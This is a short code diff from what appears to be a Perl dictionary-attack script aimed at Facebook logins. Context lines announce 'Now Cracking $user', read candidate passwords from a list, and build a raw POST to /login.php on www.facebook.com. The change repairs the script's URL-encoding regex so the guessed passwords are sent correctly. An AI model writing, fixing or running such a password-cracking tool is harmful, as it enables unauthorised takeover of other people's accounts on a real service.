@@ -61,7 +61,7 @@ print "\n[+] Now Cracking $user ...\n\n";
 
 while (my $password = <LIST>) {
 chomp ($password);
-$password =~ s/([^^A-Za-z0-9\-_.!~*'()])/ sprintf "%%%0x", ord $1 /eg;
+$password =~ s/([^A-Za-z0-9\-_.!~*'()])/ sprintf "%%%02x", ord $1 /eg;
 
 my $a = "POST /login.php HTTP/1.1";
 my $b = "Host: www.facebook.com";
